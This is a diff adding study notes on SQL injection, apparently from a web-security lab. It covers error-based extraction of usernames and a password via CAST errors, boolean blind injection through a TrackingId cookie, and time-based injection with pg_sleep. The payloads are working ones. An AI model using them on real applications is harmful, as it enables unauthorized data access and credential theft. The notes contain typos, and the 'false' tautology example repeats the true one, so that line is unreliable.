@@ -151,7 +151,27 @@ Now we want to see how the database actually selects things. We want the databas
 - `7DEfHhwCHT0aNLRC' AND 1=CAST((SELECT username FROM users) AS int)--` shows an error, but now it is due to the character limit. We can remove the ID itself to save space, since we are mainly working with the query feature.
 - `' AND 1=CAST((SELECT username FROM users) AS int)--` gives an error, but only due to the fact we chose more than 1 row. If we limit it to 1 row, it should work.
 - `' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--`, which gives back the specific detailed error we want: `administartor` is not the valud syntax type. We know `administrator` exists now, so we can find the password based off this username.
-- `' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` also fetches the password with the error.
+- `' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` also fetches the password `elgwq8wc66xcpw685qm6` with the error.
 
 ## Concept: Blind injection based on messages or timing
+
+As we learned, we can also utilize headers in some cases to do SQL injection. However, the results you receive might not be blatantly obvious. There may be no results that are shown to you, if at all. In these cases, people will use other means to see if their injections work, such as utilizing something that DOES trigger under certain conditions, or timing.
+
+Suppose that if a application sees a request with a cookie ID that existed before, it sends the user a "Welcome Back!" message. This would be our success / failure queue: if a response has the message, the query works. This could be proved by testing a simple tauntology:
+
+- `TrackingID=xyz' AND '1'='1` comes back as true, meaning the message pops up.
+- `TrackingID=xyz' AND '1'='1` is false, so the message does not show up.
+
+As long as the result is boolean, we can use this to our advantage. It can be used to confirm if tables exist:
+
+- `TrackingId=xyz' AND (SELECT 'a' FROM users LIMIT 1)='a` comes back as true, confirming `users` exists.
+
+'a' is used as a placeholder that can bypass column names to allow one to look at database names, since 'a' = 'a' is true.
+
+`TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator')='a` also makes the message show up, revealing administartor exists in the table as well.
+
+Suppose there are no visuals cues. No welcome back message, no appended results, nothing. Instead, one could rely on the behavior of the app. In this case, how long the query takes before giving us a response. We can utilize `pg_sleep(10)--` to freeze the query for 10 seconds. This succeeding would mean that the header can take injections.
+
+`TrackingId=x'||pg_sleep(10)--` closes the original query, but appends (`||` glues two strings of text together) to allow the user to do the 2nd query.
+
 
